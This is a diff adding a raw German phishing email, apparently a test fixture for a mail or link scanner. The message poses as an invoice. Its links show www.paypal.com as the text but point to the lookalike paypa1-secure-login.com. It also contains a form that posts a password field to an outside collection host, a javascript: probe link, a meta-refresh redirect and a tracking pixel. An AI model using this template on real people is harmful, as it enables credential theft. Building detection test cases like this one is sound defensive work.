@@ -1,0 +1,33 @@
+Authentication-Results: mx.firma.de; spf=pass smtp.mailfrom=mailer.com; dkim=pass header.d=mailer.com; dmarc=pass
+Received: from out.mailer.com (out.mailer.com [2a01:4f8:c0c:1::7]) by mx.firma.de
+From: =?iso-8859-1?Q?M=FCller_Versand?= <info@mailer.com>
+Subject: =?windows-1252?Q?Ihre_Rechnung_=96_Dezember_=80?=
+Date: Tue, 8 Dec 2026 08:00:00 +0100
+MIME-Version: 1.0
+Content-Type: multipart/alternative; boundary="ALT"
+
+--ALT
+Content-Type: text/plain; charset=utf-8
+
+Bitte melden Sie sich an: https://paypa1-secure-login.com/verify?id=42
+
+--ALT
+Content-Type: text/html; charset=utf-8
+Content-Transfer-Encoding: quoted-printable
+
+<html><body>
+<p>Bitte melden Sie sich an: <a href=3D"https://paypa1-secure-login.com/ver=
+ify?id=3D42">https://www.paypal.com/signin</a></p>
+<p><a href=3D"https://www.dropbox.com/scl/fi/abc123/Rechnung.pdf?rlkey=3Dxy=
+z&dl=3D0">Rechnung ansehen</a></p>
+<p><a href=3D"mailto:hilfe@paypal.com">Mail</a> <a href=3D"javascript:alert=
+(1)">x</a> <a href=3D"#top">oben</a></p>
+<form action=3D"https://collect-data.net/post.php"><input name=3D"pw"></for=
+m>
+<meta http-equiv=3D"refresh" content=3D"5;url=3Dhttps://redirect-here.org/r=
+">
+<img src=3D"https://tracking.newsletter-tool.com/pixel.gif">
+<a href=3D"https://paypa1-secure-login.com/verify?id=3D42">nochmal</a>
+<a href=3D"https://www.firma.de/impressum">Impressum www.firma.de</a>
+</body></html>
+--ALT--
